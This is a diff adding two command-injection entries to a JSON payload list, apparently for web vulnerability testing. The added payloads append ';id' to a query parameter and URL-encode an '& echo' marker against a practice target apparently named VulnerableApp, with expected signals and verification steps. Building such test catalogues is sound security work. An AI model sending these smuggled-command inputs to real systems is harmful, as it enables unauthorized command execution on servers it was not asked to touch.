@@ -38,5 +38,25 @@
     "encoding": "none",
     "expected_signal": "response delayed ~3s",
     "verify": "measure elapsed_seconds; avoid high volume"
+  },
+  {
+    "bug_class": "cmd_injection",
+    "context": "shell parameter injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/?domain=example.com;id",
+    "encoding": "none",
+    "expected_signal": "command output (uid/id) or timing difference observed",
+    "verify": "use appended ; / encoded separators; compare baseline and command output or time shift"
+  },
+  {
+    "bug_class": "cmd_injection",
+    "context": "shell parameter injection",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/CommandInjection/LEVEL_1?ipaddress=127.0.0.1%20%26%20echo%20goalcheck-8f21",
+    "encoding": "url",
+    "expected_signal": "command output (uid/id) or timing difference observed",
+    "verify": "use appended ; / encoded separators; compare baseline and command output or time shift"
   }
 ]
